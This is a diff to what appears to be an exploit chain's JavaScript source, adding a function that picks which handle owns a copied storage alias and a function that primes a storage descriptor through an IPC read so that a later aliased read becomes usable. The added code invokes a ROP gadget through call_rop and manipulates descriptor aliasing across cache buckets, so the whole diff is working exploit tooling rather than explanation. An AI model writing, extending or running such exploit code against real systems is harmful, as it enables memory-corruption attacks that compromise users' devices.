@@ -397,6 +397,56 @@ export function inspectStorageAliasCrossRead(input) {
     }
 }
 
+/**
+ * Pick the handle that owns the copied alias when the candidate array stayed original.
+ * The pin is checked first, then absorber witnesses, then the control storage.
+ */
+export function pickAliasSwapTarget(pinState, absorberStates, storageState) {
+    if (pinState === "aliased") {
+        return "pin";
+    }
+
+    const states = Array.isArray(absorberStates) ? absorberStates : [absorberStates];
+
+    if (states.includes("aliased")) {
+        return "absorber";
+    }
+
+    if (storageState === "aliased") {
+        return "storage";
+    }
+
+    return null;
+}
+
+/**
+ * Read the first block through a storage so its descriptor for bucket 0 owns a real block.
+ * The alias header rewrites only a descriptor's key and range: a handle that was never read
+ * has no block behind that entry, so priming it is what turns a header landing in its array
+ * into a usable alias and makes a later read at ALIAS_OFFSET safe. Read-only.
+ */
+export function primeStorageOffsetZero(input) {
+    const storageHandle = input?.storageHandle;
+
+    if (!storageHandle) {
+        return {ok: false, error: null, hex: null, detail: "storage handle missing"};
+    }
+
+    try {
+        const buffer = allocPage(0x1000);
+        call_rop(GADGET_MEMSET, buffer, 0xA5n, 16n);
+        const read = ipcStorageRead(storageHandle, 0, 16, buffer);
+
+        if (!read || read.error !== 0) {
+            return {ok: false, error: read?.error ?? null, hex: null, detail: "prime read failed"};
+        }
+
+        return {ok: true, error: read.error, hex: readHexBytes(buffer, 16)};
+    } catch (error) {
+        return {ok: false, error: null, hex: null, detail: String(error?.message || error)};
+    }
+}
+
 // ----- Alias readback across the cache buckets -----
 
 /*
